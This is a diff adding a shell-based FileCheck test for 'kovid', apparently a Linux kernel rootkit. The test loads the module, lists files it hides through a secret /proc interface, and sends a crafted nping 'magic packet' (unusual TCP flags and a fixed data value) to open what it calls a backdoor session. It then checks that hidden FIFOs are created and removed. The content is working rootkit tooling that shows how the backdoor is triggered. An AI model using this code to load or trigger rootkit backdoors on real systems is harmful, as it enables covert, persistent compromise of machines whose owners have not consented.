@@ -1,0 +1,109 @@
+# REQUIRES: DEBUG_ONLY
+# REQUIRES: NATIVE_TESTS
+
+# RUN: bash %s > %t.log
+# RUN: FileCheck-18 --input-file=%t.log %s
+
+sudo dmesg -c >/dev/null
+sudo insmod ../../../build/kovid.ko
+sudo bash -c "rm -f 3"  # Toggle proc interface
+
+sudo dmesg -c >/dev/null
+echo list-hidden-files > /proc/myprocname
+HIDDEN_LIST=$(sudo dmesg)
+
+DOT_COUNT=$(printf '%s\n' "$HIDDEN_LIST" | sed -n "s/.*hidden: '\(\.[^']*\)'.*/\1/p" | wc -l)
+NAME1=$(printf '%s\n' "$HIDDEN_LIST" | sed -n "s/.*hidden: '\(\.[^']*\)'.*/\1/p" | sed -n '1p')
+NAME2=$(printf '%s\n' "$HIDDEN_LIST" | sed -n "s/.*hidden: '\(\.[^']*\)'.*/\1/p" | sed -n '2p')
+P1="/tmp/$NAME1"
+P2="/tmp/$NAME2"
+
+echo "hidden temp entries: $DOT_COUNT"
+if [ "$DOT_COUNT" -eq 2 ] && [ -n "$NAME1" ] && [ -n "$NAME2" ]; then
+	echo "tty/ssl hidden names resolved"
+else
+	echo "ERROR: unexpected hidden entries"
+fi
+
+LOAD_CREATED=0
+for p in "$P1" "$P2"; do
+	timeout 0.5 cat "$p" >/dev/null 2>&1
+	rc=$?
+	case "$rc" in
+		0|124) LOAD_CREATED=1 ;;
+	esac
+done
+if [ "$LOAD_CREATED" -eq 0 ]; then
+	echo "tmp files not created at load"
+else
+	echo "ERROR: tmp file created at load"
+fi
+
+socat TCP-LISTEN:9999,reuseaddr,fork SYSTEM:"sleep 2" >/dev/null 2>&1 &
+LISTENER_PID=$!
+sleep 0.5
+
+sudo nping 127.0.0.1 --tcp -p 443 --flags Ack,rSt,pSh \
+	--source-port 9999 --data=0x7d3b1cb572f16425 -c 1 >/dev/null 2>&1
+
+SSL_PATH=""
+for i in $(seq 1 40); do
+	for p in "$P1" "$P2"; do
+		timeout 0.2 cat "$p" >/dev/null 2>&1
+		rc=$?
+		if [ "$rc" -eq 0 ] || [ "$rc" -eq 124 ]; then
+			SSL_PATH="$p"
+			break
+		fi
+	done
+	[ -n "$SSL_PATH" ] && break
+	sleep 0.25
+done
+if [ -n "$SSL_PATH" ]; then
+	echo "ssl fifo created on backdoor session"
+else
+	echo "ERROR: ssl fifo not created on backdoor session"
+	SSL_PATH="$P1"
+fi
+
+kill "$LISTENER_PID" 2>/dev/null || true
+wait "$LISTENER_PID" 2>/dev/null || true
+
+SSL_REMOVED=0
+for i in $(seq 1 40); do
+	timeout 0.2 cat "$SSL_PATH" >/dev/null 2>&1
+	rc=$?
+	if [ "$rc" -ne 0 ] && [ "$rc" -ne 124 ]; then
+		SSL_REMOVED=1
+		break
+	fi
+	sleep 0.25
+done
+if [ "$SSL_REMOVED" -eq 1 ]; then
+	echo "ssl fifo removed after session"
+else
+	echo "ERROR: ssl fifo left after session"
+fi
+
+sudo rmmod kovid
+sleep 1
+
+if [ ! -e "$SSL_PATH" ]; then
+	echo "ssl fifo removed on unload"
+else
+	echo "ERROR: ssl fifo left after unload"
+fi
+
+if sudo dmesg | grep -q "Error removing"; then
+	echo "ERROR: cleanup error logged"
+else
+	echo "no cleanup errors in dmesg"
+fi
+
+# CHECK: hidden temp entries: 2
+# CHECK: tty/ssl hidden names resolved
+# CHECK: tmp files not created at load
+# CHECK: ssl fifo created on backdoor session
+# CHECK: ssl fifo removed after session
+# CHECK: ssl fifo removed on unload
+# CHECK: no cleanup errors in dmesg
